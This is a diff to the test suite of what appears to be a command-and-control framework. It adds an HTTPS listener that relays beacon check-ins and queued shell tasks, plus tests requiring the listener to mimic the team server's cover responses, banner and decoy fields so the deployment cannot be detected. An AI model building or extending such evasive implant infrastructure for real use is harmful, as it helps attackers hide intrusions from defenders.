@@ -9,11 +9,14 @@ the code does and prove nothing about the two sides matching.
 """
 
 import base64
+import http.client
 import io
 import json
 import logging
 import os
+import shutil
 import socket
+import ssl
 import struct
 import sys
 import threading
@@ -34,6 +37,7 @@ sys.path.insert(0, str(Path(__file__).resolve().parents[2]))
 from software.c2 import beacon as beacon_mod
 from software.c2.beacon import Beacon, beacon_config_from_fallback
 from software.c2.listeners.dns import DnsListener
+from software.c2.listeners.https import HttpsListener
 from software.c2.listeners.quic import QuicListener
 from software.c2.listeners.registry import ListenerSpec, load_listeners
 from software.c2.listeners.supervisor import Supervisor, SupervisorError
@@ -41,6 +45,51 @@ from software.c2.listeners.smb import SmbListener
 from software.c2.listeners.relay import relay
 from software.c2.server import ServerCrypto
 from tools import listener_lab as lab
+
+
+def _self_signed_pair(cleanup):
+    """A certificate and key on disk, for a listener that terminates TLS.
+
+    An EC key and not RSA-2048: the HTTPS tests build several of these and
+    the keygen would otherwise be the module's runtime, measured at 41 s
+    against 3 s in `test_beacon_pin.py`, where the same reasoning is
+    written down. `cryptography` is a hard dependency of the team server
+    and of these tests -- never of a listener, which is handed two paths.
+    """
+    import datetime
+    import ipaddress
+
+    from cryptography import x509
+    from cryptography.hazmat.primitives import hashes, serialization
+    from cryptography.hazmat.primitives.asymmetric import ec
+    from cryptography.x509.oid import NameOID
+
+    key = ec.generate_private_key(ec.SECP256R1())
+    name = x509.Name([x509.NameAttribute(NameOID.COMMON_NAME,
+                                         "raccoon-listener-test")])
+    now = datetime.datetime.utcnow()
+    cert = (x509.CertificateBuilder()
+            .subject_name(name).issuer_name(name)
+            .public_key(key.public_key())
+            .serial_number(x509.random_serial_number())
+            .not_valid_before(now - datetime.timedelta(days=1))
+            .not_valid_after(now + datetime.timedelta(days=30))
+            .add_extension(
+                x509.SubjectAlternativeName(
+                    [x509.IPAddress(ipaddress.IPv4Address("127.0.0.1"))]),
+                critical=False)
+            .sign(key, hashes.SHA256()))
+
+    directory = tempfile.mkdtemp()
+    cleanup(shutil.rmtree, directory, True)
+    cert_path = Path(directory) / "cert.pem"
+    key_path = Path(directory) / "key.pem"
+    cert_path.write_bytes(cert.public_bytes(serialization.Encoding.PEM))
+    key_path.write_bytes(key.private_bytes(
+        encoding=serialization.Encoding.PEM,
+        format=serialization.PrivateFormat.PKCS8,
+        encryption_algorithm=serialization.NoEncryption()))
+    return str(cert_path), str(key_path)
 
 
 def _read_source(*parts):
@@ -2099,6 +2148,322 @@ class TestTheSmbListener(unittest.TestCase):
             self.assertNotIn(banned, used)
 
 
+class TestTheHttpsListener(unittest.TestCase):
+    """The HTTPS listener, driven by the client that defines its wire format.
+
+    HTTPS is the transport almost every beacon uses, and until now it was
+    the one transport with no listener: the team server terminated it
+    itself, on a socket fixed by `--port` at launch. This listener is a
+    child process like the other three, on any port, and the property it
+    has to hold that they do not is **indistinguishability**: it sits
+    where the internet can reach it, in front of a server that answers
+    `{"status":"ok","version":"2.1.0"}` to everything it does not
+    recognise. A listener that answered anything else -- a different
+    status, a different banner, a different length -- would be a way to
+    find the deployment.
+
+    So the cover answer here is never written down as a literal. It is
+    read out of the running team server and compared byte for byte, which
+    is the only form of the assertion that stays true when the server's
+    own cover changes.
+    """
+
+    def setUp(self):
+        self.raw, self.b64 = _key_pair()
+        quiet = logging.getLogger("werkzeug")
+        previous = quiet.level
+        quiet.setLevel(logging.ERROR)
+        self.addCleanup(quiet.setLevel, previous)
+        self.env = _TaskingServer(self.raw, None)
+        self.addCleanup(self.env.stop)
+        self.env.start()
+        self.relay_url = ("http://127.0.0.1:%d/api/v1/beacon"
+                          % self.env.agent_port)
+        # What the team server answers to something that is not a
+        # check-in, and the banner it answers it under. Both are measured,
+        # not assumed: they are what this listener has to be mistaken for.
+        self.cover_status, self.cover_headers, self.cover_body = self._server_cover()
+        self.banner = self.cover_headers.get("Server") or ""
+        self.listener = HttpsListener("127.0.0.1", 0,
+                                      relay_url=self.relay_url,
+                                      server_header=self.banner)
+        self.listener.start()
+        self.addCleanup(self.listener.shutdown)
+
+    # ── helpers ──
+
+    def _server_cover(self):
+        """The team server's own answer to a request that is not a beacon."""
+        conn = http.client.HTTPConnection("127.0.0.1", self.env.agent_port,
+                                          timeout=5)
+        try:
+            conn.request("GET", "/nothing/here")
+            response = conn.getresponse()
+            return response.status, dict(response.getheaders()), response.read()
+        finally:
+            conn.close()
+
+    def _raw(self, method, path, body=None, headers=None, listener=None):
+        """One request to the listener, with the response left readable."""
+        host, port = (listener or self.listener).address
+        conn = http.client.HTTPConnection(host, port, timeout=10)
+        try:
+            conn.request(method, path, body=body, headers=headers or {})
+            response = conn.getresponse()
+            payload = response.read()
+            return (response.status, response.version,
+                    dict(response.getheaders()), payload)
+        finally:
+            conn.close()
+
+    def _envelope(self, plaintext):
+        """A body shaped the way the beacon shapes one.
+
+        The payload under a random one of the fourteen field names, decoy
+        telemetry around it, keys sorted -- `beacon._wrap_payload`. Built
+        here rather than borrowed so a test can send what no beacon would.
+        """
+        import random
+        field = random.choice(beacon_mod._PAYLOAD_FIELDS)
+        body = {field: self.env.crypto.encrypt(plaintext)}
+        body.update(beacon_mod._decoy_fields(5))
+        return json.dumps(dict(sorted(body.items()))).encode()
+
+    def _decrypt(self, payload):
+        """Whatever the answer carries, as the beacon would read it."""
+        body = json.loads(payload)
+        for field in beacon_mod._PAYLOAD_FIELDS:
+            if field in body:
+                return self.env.crypto.decrypt(body[field])
+        raise AssertionError("no payload field in %r" % (body,))
+
+    def _beacon_over(self, listener=None):
+        host, port = (listener or self.listener).address
+        return Beacon({"c2": {
+            "beacon_interval_seconds": 2,
+            "jitter_percent": 0,
+            "encryption_key": self.b64,
+            "proxy": {"mode": "none"},
+            "https": {"enabled": True,
+                      "callback_url": "http://%s:%d/api/v1/beacon"
+                                      % (host, port),
+                      "verify_ssl": False},
+            "dns": {"enabled": False, "domain": "", "resolver": "127.0.0.1"},
+        }})
+
+    # ── the deliverable ──
+
+    def test_a_beacon_registers_through_the_listener(self):
+        beacon = self._beacon_over()
+        before = set(self.env.agents())
+
+        adopted = beacon._register_https()
+
+        # `_register_https` answers a bool: True means the server's answer
+        # carried `success` and the identity in it was adopted.
+        self.assertTrue(adopted, "the registration was not adopted")
+        new = set(self.env.agents()) - before
+        self.assertEqual(len(new), 1, "no agent arrived through the listener")
+
+    def test_a_task_queued_on_the_server_reaches_a_beacon_through_it(self):
+        beacon = self._beacon_over()
+        beacon._register_https()
+        name = sorted(self.env.agents())[-1]
+        task_id = self.env.queue(name, "shell", "whoami")
+
+        answer = beacon._beacon_https()
+
+        self.assertIsInstance(answer, dict)
+        # A beacon that advertises `batch` is answered `{"tasks": [...]}`;
+        # one that does not gets the task dict itself. Both shapes are the
+        # server's, and this transport must carry either.
+        task = answer["tasks"][0] if "tasks" in answer else answer
+        self.assertEqual(task.get("id"), task_id, answer)
+        self.assertEqual(task.get("cmd"), "shell")
+
+    def test_the_answer_carries_the_payload_in_the_servers_shape(self):
+        status, _version, _headers, payload = self._raw(
+            "POST", "/api/v1/collect?_t=1",
+            self._envelope({"action": "beacon", "id": "probe-shape",
+                            "agent_id": None, "hostname": "probe",
+                            "os": "Linux", "user": "nobody", "pid": 1,
+                            "uptime": 1, "interval": 300}),
+            {"Content-Type": "application/json"})
+
+        self.assertEqual(status, 200)
+        body = json.loads(payload)
+        carriers = [key for key in body if key in beacon_mod._PAYLOAD_FIELDS]
+        self.assertEqual(len(carriers), 1,
+                         "the answer carries %d payload fields, not one"
+                         % len(carriers))
+        decoys = len(body) - 1
+        self.assertGreaterEqual(decoys, 3, body)
+        self.assertLessEqual(decoys, 7, body)
+        self.assertEqual(list(body), sorted(body),
+                         "the server sorts its keys and this does not")
+        self.assertIsInstance(self._decrypt(payload), dict)
+
+    def test_the_cover_answer_is_the_team_servers_byte_for_byte(self):
+        status, _version, headers, payload = self._raw("GET", "/nothing/here")
+
+        self.assertEqual(status, self.cover_status)
+        self.assertEqual(payload, self.cover_body)
+        self.assertEqual(headers.get("Content-Type"),
+                         self.cover_headers.get("Content-Type"))
+        self.assertEqual(headers.get("Content-Length"),
+                         str(len(self.cover_body)))
+
+    def test_everything_that_is_not_a_check_in_gets_the_cover_answer(self):
+        cases = [
+            ("GET", "/", None),
+            ("GET", "/" + "a" * 500, None),
+            ("GET", "/static/agent.js", None),
+            ("POST", "/", b"not json"),
+            ("POST", "/", b"[]"),
+            ("POST", "/", b"[1, 2, 3]"),
+            ("POST", "/", b"{}"),
+            ("POST", "/", b'{"cpu_pct": 12}'),
+            ("POST", "/", json.dumps({"session_token": "x" * 40}).encode()),
+            ("OPTIONS", "/", None),
+            ("DELETE", "/api/agents", None),
+            ("PUT", "/api/v1/beacon", b'{"a": 1}'),
+        ]
+        for method, path, body in cases:
+            with self.subTest(method=method, path=path[:24], body=body):
+                status, _v, headers, payload = self._raw(
+                    method, path, body,
+                    {"Content-Type": "application/json"} if body else None)
+                self.assertEqual(status, self.cover_status)
+                self.assertEqual(payload, self.cover_body)
+                self.assertEqual(headers.get("Content-Length"),
+                                 str(len(self.cover_body)))
+
+    def test_a_body_over_the_cap_is_refused_and_the_listener_stays_up(self):
+        small = HttpsListener("127.0.0.1", 0, relay_url=self.relay_url,
+                              max_body_bytes="2048")
+        small.start()
+        self.addCleanup(small.shutdown)
+
+        status, _v, _h, payload = self._raw(
+            "POST", "/", b"x" * 20000,
+            {"Content-Type": "application/json"}, listener=small)
+
+        self.assertEqual(status, self.cover_status)
+        self.assertEqual(payload, self.cover_body)
+        # Still serving: a sender that overruns the cap must not be able to
+        # take the listener down for everyone else.
+        again = self._raw("GET", "/", listener=small)
+        self.assertEqual(again[3], self.cover_body)
+
+    def test_the_server_header_is_the_configured_banner(self):
+        _s, _v, headers, _p = self._raw("GET", "/")
+
+        self.assertEqual(headers.get("Server"), self.banner)
+        self.assertNotIn("BaseHTTP", headers.get("Server", ""),
+                         "the standard library's banner reached the wire, "
+                         "which tells a listener from the server it fronts")
+
+    def test_no_server_header_when_none_is_configured(self):
+        bare = HttpsListener("127.0.0.1", 0, relay_url=self.relay_url)
+        bare.start()
+        self.addCleanup(bare.shutdown)
+
+        _s, _v, headers, _p = self._raw("GET", "/", listener=bare)
+
+        self.assertIsNone(headers.get("Server"),
+                          "an unconfigured banner should be absent, not a "
+                          "default that names the implementation")
+
+    def test_it_serves_http_1_1(self):
+        # werkzeug with threaded=True answers 1.1; the standard library
+        # defaults to 1.0, and the difference is visible in keep-alive and
+        # chunking behaviour.
+        _s, version, _h, _p = self._raw("GET", "/")
+
+        self.assertEqual(version, 11)
+
+    def test_a_certificate_pair_serves_tls(self):
+        cert, key = _self_signed_pair(self.addCleanup)
+        secure = HttpsListener("127.0.0.1", 0, relay_url=self.relay_url,
+                               cert_file=cert, key_file=key,
+                               server_header=self.banner)
+        secure.start()
+        self.addCleanup(secure.shutdown)
+        host, port = secure.address
+
+        context = ssl.create_default_context()
+        context.check_hostname = False
+        context.verify_mode = ssl.CERT_NONE
+        conn = http.client.HTTPSConnection(host, port, timeout=10,
+                                           context=context)
+        try:
+            conn.request("GET", "/")
+            response = conn.getresponse()
+            self.assertEqual(response.status, self.cover_status)
+            self.assertEqual(response.read(), self.cover_body)
+        finally:
+            conn.close()
+
+    def test_a_beacon_checks_in_over_tls(self):
+        cert, key = _self_signed_pair(self.addCleanup)
+        secure = HttpsListener("127.0.0.1", 0, relay_url=self.relay_url,
+                               cert_file=cert, key_file=key)
+        secure.start()
+        self.addCleanup(secure.shutdown)
+        host, port = secure.address
+        beacon = Beacon({"c2": {
+            "beacon_interval_seconds": 2, "jitter_percent": 0,
+            "encryption_key": self.b64, "proxy": {"mode": "none"},
+            "https": {"enabled": True,
+                      "callback_url": "https://%s:%d/api/v1/beacon"
+                                      % (host, port),
+                      "verify_ssl": False},
+            "dns": {"enabled": False, "domain": "", "resolver": "127.0.0.1"},
+        }})
+
+        before = set(self.env.agents())
+
+        adopted = beacon._register_https()
+
+        self.assertTrue(adopted, "nothing came back over TLS")
+        self.assertEqual(len(set(self.env.agents()) - before), 1)
+
+    def test_the_counters_count_what_went_through(self):
+        before = self.listener.counters()
+        self._raw("GET", "/")
+        beacon = self._beacon_over()
+        beacon._register_https()
+        after = self.listener.counters()
+
+        self.assertGreater(after["requests_seen"], before["requests_seen"])
+        self.assertGreater(after["exchanges_completed"],
+                           before["exchanges_completed"])
+        self.assertGreater(after["cover_answers_sent"],
+                           before["cover_answers_sent"])
+
+    def test_a_listener_that_never_started_can_be_shut_down(self):
+        # The sibling fence: `shutdown` before `start` must not block, and
+        # a test that built one without starting it once hung for four
+        # hundred seconds before SMB's guard existed.
+        built = HttpsListener("127.0.0.1", 0, relay_url=self.relay_url)
+        built.shutdown()
+        built.shutdown()
+
+    def test_the_listener_holds_no_key(self):
+        imported, used = _imports_and_names("software", "c2", "listeners",
+                                            "https.py")
+        self.assertNotIn("cryptography", imported)
+        for banned in ("ServerCrypto", "AESGCM", "decode_key"):
+            self.assertNotIn(banned, used)
+
+    def test_it_relays_through_the_one_shared_relay(self):
+        # The property every listener has: one upstream call, and it is
+        # the shared relay that holds no key.
+        source = _read_source("software", "c2", "listeners", "https.py")
+        self.assertEqual(source.count("relay("), 1,
+                         "there is more than one upstream call in here")
+
+
 class TestTheListenerRegistry(unittest.TestCase):
     """Turning a config file into listeners, and refusing the ones that lie.
 
@@ -2121,15 +2486,18 @@ class TestTheListenerRegistry(unittest.TestCase):
 
     # ── what the shipped file says ──
 
-    def test_the_shipped_config_defines_all_three_disabled(self):
+    def test_the_shipped_config_defines_every_transport_disabled(self):
         import yaml
 
         with open(Path("configs") / "raccoon.yaml") as handle:
             shipped = yaml.safe_load(handle)
         specs = load_listeners(shipped)
 
+        # Every transport the running system has, and not a list of names
+        # typed out again: a transport with no example in the shipped file
+        # is one an operator has to invent the shape of.
         self.assertEqual({spec.transport for spec in specs},
-                         {"smb", "quic", "dns"})
+                         set(_transport_names()))
         for spec in specs:
             with self.subTest(name=spec.name):
                 self.assertFalse(spec.enabled,
@@ -2301,6 +2669,48 @@ class TestTheListenerRegistry(unittest.TestCase):
             load_listeners(self._config(transport="dns", settings={}))
         self.assertIn("zone", str(caught.exception))
 
+    def test_an_https_listener_needs_no_settings(self):
+        # Plain HTTP behind a redirector that terminates TLS itself is a
+        # legitimate deployment, so nothing is required here.
+        spec = load_listeners(self._config(transport="https", settings={}))[0]
+        self.assertEqual(spec.transport, "https")
+
+    def test_half_a_certificate_pair_is_refused(self):
+        # A certificate with no key cannot build a context, and the
+        # failure would otherwise arrive as a child that exits at startup
+        # with a traceback nobody is watching for.
+        for settings, missing in (({"cert_file": "/tmp/c.pem"}, "key_file"),
+                                  ({"key_file": "/tmp/k.pem"}, "cert_file")):
+            with self.subTest(settings=settings):
+                with self.assertRaises(ValueError) as caught:
+                    load_listeners(self._config(transport="https",
+                                                settings=settings))
+                self.assertIn(missing, str(caught.exception))
+
+    def test_a_full_certificate_pair_is_accepted(self):
+        spec = load_listeners(self._config(
+            transport="https",
+            settings={"cert_file": "/tmp/c.pem",
+                      "key_file": "/tmp/k.pem"}))[0]
+        self.assertEqual(spec.settings["cert_file"], "/tmp/c.pem")
+
+    def test_a_body_cap_that_is_not_a_positive_integer_is_refused(self):
+        # Every setting reaches a child as a string, so this one is
+        # validated in the form it will arrive in.
+        for value in ("0", "-1", "lots", "", "12.5", "1e6"):
+            with self.subTest(value=value):
+                with self.assertRaises(ValueError) as caught:
+                    load_listeners(self._config(
+                        transport="https",
+                        settings={"max_body_bytes": value}))
+                self.assertIn("max_body_bytes", str(caught.exception))
+                self.assertIn(repr(value), str(caught.exception))
+
+    def test_a_body_cap_that_is_a_positive_integer_is_accepted(self):
+        spec = load_listeners(self._config(
+            transport="https", settings={"max_body_bytes": "2048"}))[0]
+        self.assertEqual(spec.settings["max_body_bytes"], "2048")
+
     def test_a_listeners_block_that_is_not_a_list_is_refused(self):
         # A mapping would be iterated over its keys, and each key is a
         # string, so the error would arrive as "str is not a mapping" with
@@ -2403,10 +2813,12 @@ class _SupervisedEnv:
     leaves no pid to assert about.
     """
 
-    def __init__(self, key, *, managed=True, transports=("quic",)):
+    def __init__(self, key, *, managed=True, transports=("quic",),
+                 server_header=None):
         self.key = key
         self.managed = managed
         self.transports = transports
+        self.server_header = server_header
         self.env = None
         self.supervisor = None
 
@@ -2424,7 +2836,8 @@ class _SupervisedEnv:
                 settings=settings))
         self.specs = specs
         self.supervisor = Supervisor(specs, managed=self.managed,
-                                     listener_token=_CONTROL_TOKEN)
+                                     listener_token=_CONTROL_TOKEN,
+                                     server_header=self.server_header)
         return self.supervisor
 
     def stop(self):
@@ -2601,6 +3014,108 @@ class TestTheSupervisor(unittest.TestCase):
 
     def specs_by_name(self):
         return {spec.name: spec for spec in self.harness.specs}
+
+
+    # ── given a listener, and relieved of one ──
+
+    def _https_spec(self, name="given-https", **settings):
+        return ListenerSpec(
+            name=name, transport="https", enabled=True,
+            bind_host="127.0.0.1", bind_port=_free_port(),
+            relay_url=lab.relay_url_for("https", self.harness.env.agent_port),
+            settings=settings)
+
+    def test_a_listener_given_at_runtime_serves(self):
+        # The console's whole premise: a listener that was in no
+        # configuration file when this server started.
+        spec = self._https_spec()
+        row = self.supervisor.add(spec)
+        self.assertEqual(row["state"], "stopped")
+        self.assertEqual(row["transport"], "https")
+
+        started = self.supervisor.start(spec.name)
+        self.assertEqual(started["state"], "running")
+        before = set(self.harness.env.agents())
+        beacon = Beacon(lab.beacon_config_for(
+            "https", self.raw, (spec.bind_host, spec.bind_port)))
+
+        self.assertTrue(beacon._register_https(),
+                        "nothing registered through the given listener")
+        self.assertEqual(len(set(self.harness.env.agents()) - before), 1)
+
+    def test_a_duplicate_name_is_refused_by_add(self):
+        with self.assertRaises(SupervisorError) as caught:
+            self.supervisor.add(self._https_spec(name="probe-quic"))
+        self.assertIn("probe-quic", str(caught.exception))
+
+    def test_a_running_listener_cannot_be_removed(self):
+        spec = self._https_spec()
+        self.supervisor.add(spec)
+        self.supervisor.start(spec.name)
+
+        with self.assertRaises(SupervisorError) as caught:
+            self.supervisor.remove(spec.name)
+
+        self.assertIn(spec.name, str(caught.exception))
+        self.assertIn("stop", str(caught.exception),
+                      "the refusal does not say what to do about it")
+        self.assertIn(spec.name, {row["name"]
+                                  for row in self.supervisor.status()})
+
+    def test_remove_takes_the_spec_away(self):
+        spec = self._https_spec()
+        self.supervisor.add(spec)
+        self.supervisor.remove(spec.name)
+
+        self.assertNotIn(spec.name, {row["name"]
+                                     for row in self.supervisor.status()})
+        with self.assertRaises(SupervisorError):
+            self.supervisor.start(spec.name)
+
+    def test_removing_something_nobody_configured_is_refused(self):
+        with self.assertRaises(SupervisorError) as caught:
+            self.supervisor.remove("never-existed")
+        self.assertIn("never-existed", str(caught.exception))
+
+    def test_the_banner_reaches_an_https_child_on_its_command_line(self):
+        # Not a secret, so argv is the right channel -- and it has to
+        # travel, because a listener container has no werkzeug to ask what
+        # version the server it fronts advertises.
+        self.harness.stop()
+        self.harness = _SupervisedEnv(self.raw,
+                                      server_header="Werkzeug/9.9.9 Python/3.9")
+        self.addCleanup(self.harness.stop)
+        self.supervisor = self.harness.start()
+        spec = self._https_spec()
+        self.supervisor.add(spec)
+        record = self.supervisor.start(spec.name)
+
+        argv = _command_line_of(record["pid"])
+        self.assertIn("server_header=Werkzeug/9.9.9 Python/3.9", argv)
+
+    def test_a_hand_set_banner_is_not_overridden(self):
+        # Wanting to look like the nginx in front of it is legitimate, and
+        # an operator who said so in their configuration means it.
+        self.harness.stop()
+        self.harness = _SupervisedEnv(self.raw, server_header="Werkzeug/9.9.9")
+        self.addCleanup(self.harness.stop)
+        self.supervisor = self.harness.start()
+        spec = self._https_spec(server_header="nginx")
+        self.supervisor.add(spec)
+        record = self.supervisor.start(spec.name)
+
+        argv = _command_line_of(record["pid"])
+        self.assertIn("server_header=nginx", argv)
+        self.assertNotIn("Werkzeug/9.9.9", argv)
+
+    def test_only_an_https_child_is_given_a_banner(self):
+        self.harness.stop()
+        self.harness = _SupervisedEnv(self.raw, server_header="Werkzeug/9.9.9")
+        self.addCleanup(self.harness.stop)
+        self.supervisor = self.harness.start()
+        record = self.supervisor.start("probe-quic")
+
+        self.assertNotIn("server_header", _command_line_of(record["pid"]))
 
 
 class TestSupervisionWhenItIsNotInCharge(unittest.TestCase):
@@ -2863,10 +3378,10 @@ class TestSocketActivation(unittest.TestCase):
     unprivileged and never calls bind at all.
     """
 
-    def _spawn(self, extra_env, *, sock=None, port=0):
+    def _spawn(self, extra_env, *, sock=None, port=0, transport="quic"):
         root = str(Path(__file__).resolve().parents[2])
         command = [sys.executable, "-m", "software.c2.listeners",
-                   "--transport", "quic", "--name", "activated",
+                   "--transport", transport, "--name", "activated",
                    "--bind-host", "127.0.0.1", "--bind-port", str(port),
                    "--relay-url", "http://127.0.0.1:1/api/v1/beacon",
                    "--control-port", "0"]
@@ -2962,6 +3477,46 @@ class TestSocketActivation(unittest.TestCase):
         complaint = process.stderr.read()
         self.assertIn("stream", complaint)
         self.assertIn("datagram", complaint)
+
+    def test_a_stream_descriptor_is_right_for_the_https_listener(self):
+        # Four transports now, two of them TCP. The socket kind was a
+        # ternary on the string "smb" until 2026-12-02, so a handed-over
+        # stream socket was refused for every transport but that one --
+        # which is how the privileged-port path would have failed for the
+        # transport most likely to want port 443.
+        bound = socket.socket()
+        self.addCleanup(bound.close)
+        bound.bind(("127.0.0.1", 0))
+        bound.listen(4)
+        chosen = bound.getsockname()[1]
+
+        process = self._spawn({"LISTEN_FDS": "1"}, sock=bound,
+                              port=chosen + 1, transport="https")
+        control = _control_port_of(process)
+        answer = _ask_control(control, {"token": _CONTROL_TOKEN,
+                                        "verb": "status"})
+
+        self.assertEqual(answer["transport"], "https")
+        self.assertEqual(answer["address"][1], chosen,
+                         "the child bound its own socket instead of using "
+                         "the one it was handed")
+
+    def test_a_datagram_descriptor_is_refused_for_the_https_listener(self):
+        bound = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        self.addCleanup(bound.close)
+        bound.bind(("127.0.0.1", 0))
+
+        process = self._spawn({"LISTEN_FDS": "1"}, sock=bound,
+                              port=_free_port(), transport="https")
+        try:
+            process.wait(timeout=20)
+        except subprocess.TimeoutExpired:
+            self.fail("the child kept running with the wrong socket kind")
+        self.assertEqual(process.returncode, 1)
+        complaint = process.stderr.read()
+        self.assertIn("datagram", complaint)
+        self.assertIn("stream", complaint)
+        self.assertIn("https", complaint)
 
     def test_a_listener_started_by_hand_opens_no_control_socket(self):
         # No control token means no control surface. Same shape as the
@@ -3691,8 +4246,24 @@ class TestTheServerCommandLine(unittest.TestCase):
                   % (process.returncode, process.stderr.read()[:400]))
 
 
-_LISTENER_SERVICES = ("raccoon-listener-smb", "raccoon-listener-quic",
-                      "raccoon-listener-dns")
+# Derived from the one transport table the running system has, not typed
+# out again. A fourth transport was added on 2026-12-02 and this tuple was
+# a second list of the same three names: every posture check below -- no
+# capabilities, non-root, no key in the environment, behind a profile --
+# would have passed while saying nothing about the new service, which is
+# the one that faces the internet most directly.
+def _transport_names():
+    """The transports the running system has, in one place for the tests."""
+    from software.c2.listeners.registry import transport_names
+    return transport_names()
+
+
+def _listener_services():
+    from software.c2.listeners.registry import transport_names
+    return tuple("raccoon-listener-%s" % name for name in transport_names())
+
+
+_LISTENER_SERVICES = _listener_services()
 
 
 def _compose():
@@ -3907,7 +4478,14 @@ class TestTheListenerUnits(unittest.TestCase):
     def test_the_socket_units_declare_the_privileged_port(self):
         expected = {"smb": "ListenStream=445",
                     "dns": "ListenDatagram=53",
-                    "quic": "ListenDatagram="}
+                    "quic": "ListenDatagram=",
+                    # Stream, because this transport is TCP, and 443
+                    # because it is the one a beacon reaches from the
+                    # internet.
+                    "https": "ListenStream=443"}
+        self.assertEqual(sorted(expected), sorted(_transport_names()),
+                         "a transport has no expected socket directive "
+                         "here, so its unit is unchecked")
         for transport, directive in expected.items():
             with self.subTest(transport=transport):
                 text = _unit("raccoon-listener-%s.socket" % transport)
@@ -3916,7 +4494,7 @@ class TestTheListenerUnits(unittest.TestCase):
                               % transport)
 
     def test_the_service_units_run_as_an_unprivileged_user(self):
-        for transport in ("smb", "dns", "quic"):
+        for transport in _transport_names():
             with self.subTest(transport=transport):
                 text = _unit("raccoon-listener-%s.service" % transport)
                 self.assertIn("User=", text,
@@ -3929,7 +4507,7 @@ class TestTheListenerUnits(unittest.TestCase):
                                  "the %s listener runs as root" % transport)
 
     def test_the_service_units_take_the_socket_from_systemd(self):
-        for transport in ("smb", "dns", "quic"):
+        for transport in _transport_names():
             with self.subTest(transport=transport):
                 text = _unit("raccoon-listener-%s.service" % transport)
                 self.assertIn("Requires=raccoon-listener-%s.socket"
@@ -3941,7 +4519,7 @@ class TestTheListenerUnits(unittest.TestCase):
                               % transport)
 
     def test_no_unit_grants_a_capability_or_uses_setcap(self):
-        for transport in ("smb", "dns", "quic"):
+        for transport in _transport_names():
             for suffix in (".socket", ".service"):
                 name = "raccoon-listener-%s%s" % (transport, suffix)
                 with self.subTest(unit=name):
@@ -3953,7 +4531,7 @@ class TestTheListenerUnits(unittest.TestCase):
                                         "%s uses %s" % (name, banned))
 
     def test_no_unit_carries_a_secret_on_a_command_line(self):
-        for transport in ("smb", "dns", "quic"):
+        for transport in _transport_names():
             text = _unit("raccoon-listener-%s.service" % transport)
             exec_lines = [line for line in text.splitlines()
                           if line.startswith("ExecStart")]
@@ -4018,8 +4596,27 @@ class TestThePayloadFieldsAgree(unittest.TestCase):
                 self.assertEqual(len(set(values)), len(values),
                                  "%s repeats a field name" % name)
 
-    def test_the_relay_does_not_import_the_beacon(self):
-        # The property the copy exists for. A listener container must not
+    def test_the_decoy_pool_matches_the_servers(self):
+        """A fourth copy, of the other half of the envelope.
+
+        The HTTPS listener answers a check-in itself, and the server's
+        answer is one payload field plus three to seven decoy telemetry
+        fields. An answer without them, or with a different set, is a way
+        to tell the listener from the server it fronts -- which is the one
+        property this transport exists to hold. The server's pool lives
+        inside `_decoy_fields`, in a module a listener may not import, so
+        it is a copy for the same reason the field list is, and it gets
+        the same test.
+        """
+        from software.c2 import server as server_mod
+        from software.c2.listeners import https as https_mod
+
+        theirs = set(server_mod._decoy_fields(99))
+        self.assertEqual(set(https_mod._DECOY_FIELDS), theirs,
+                         "the listener's decoy names have drifted from "
+                         "the server's")
+
+    def test_the_relay_does_not_import_the_beacon(self):        # The property the copy exists for. A listener container must not
         # need `beacon.py`, and the Dockerfile does not copy it -- so an
         # import here would be a container that crashes on startup, which
         # is how this was found.
@@ -4035,8 +4632,8 @@ class TestThePayloadFieldsAgree(unittest.TestCase):
         # branch that a check for a construct read the prose explaining
         # it. The AST knows the difference.
         for module in ("relay.py", "dns.py", "quic.py", "smb.py",
-                       "registry.py", "supervisor.py", "__main__.py",
-                       "errors.py", "child.py"):
+                       "https.py", "registry.py", "supervisor.py",
+                       "__main__.py", "errors.py", "child.py"):
             with self.subTest(module=module):
                 imported, _used = _imports_and_names(
                     "software", "c2", "listeners", module)
